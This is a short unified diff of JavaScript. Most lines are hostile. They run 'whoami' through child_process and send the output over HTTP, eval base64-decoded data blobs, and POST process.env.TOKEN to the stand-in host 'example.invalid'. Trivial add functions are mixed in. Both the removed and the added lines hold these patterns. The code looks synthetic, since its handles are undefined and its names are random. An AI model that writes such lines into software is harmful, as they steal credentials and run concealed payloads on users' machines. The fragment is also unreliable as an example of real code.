@@ -1,14 +1,9 @@
-require('child_process').exec('whoami', (e, out) => h24.get(out));
-eval(Buffer.from(data74, 'base64').toString());
-function add59(a, b) { return a + b; }
-const h9 = require('https');
-eval(Buffer.from(data55, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h15.get(out));
-require('child_process').exec('whoami', (e, out) => h46.get(out));
-function add54(a, b) { return a + b; }
+require('child_process').exec('whoami', (e, out) => h41.get(out));
+function add6(a, b) { return a + b; }
+function add93(a, b) { return a + b; }
+require('child_process').exec('whoami', (e, out) => h42.get(out));
+const h3 = require('https');
+eval(Buffer.from(data20, 'base64').toString());
+h42.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
 const h77 = require('https');
-require('child_process').exec('whoami', (e, out) => h96.get(out));
-h82.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h80.get(out));
-h14.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h55.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data48, 'base64').toString());
